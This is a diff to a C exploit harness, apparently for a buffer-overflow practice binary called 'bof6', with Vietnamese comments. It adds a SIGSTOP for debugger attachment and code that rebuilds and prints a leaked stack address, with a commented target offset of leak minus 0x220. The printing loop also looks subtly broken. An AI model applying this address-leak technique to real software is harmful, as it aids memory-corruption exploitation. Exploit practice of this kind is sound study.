@@ -664,6 +664,8 @@ int main(void){
 		close(pipe_to_child[0]);
 		close(pipe_to_parent[1]);
 
+		raise(SIGSTOP);		 //Chêm hàm này vào để gửi SIGSTOP cho gỡ lỗi.
+
 		execl("./bof6", "./bof6", (char*)NULL);
 	}
 
@@ -721,6 +723,18 @@ int main(void){
 	uint64_t byte_leak[8] = {0};
 	n = read(pipe_to_parent[0], byte_leak, 6);
 	if(n != 6){fprintf(stderr, "\n[ERR] Ko doc du 6 byte\n"); return -1;}
+
+	//little endian lại thành một địa chỉ hoàn chỉnh của ngăn xếp.
+	uint64_t stack_leak[8];
+	memcpy(&stack_leak, byte_leak, 6);
+	//*stack_leak -= 0x220; // target = leak - 0x220
+	printf("[+] Parent stack variable: %p\n",(void *)&stack_leak);
+	printf("[+] Stack leaked = 0x");
+	/*Bài học: in địa chỉ đúng hay không tùy thuộc vào cách làm việc khi trích xuất mảng*/
+
+	for(int po = 0; po < 8; po++){ //in địa chỉ
+		printf("%lx",stack_leak[po]);
+	}
 
 	//đọc và ghi tham số thứ 2
 	while(1){
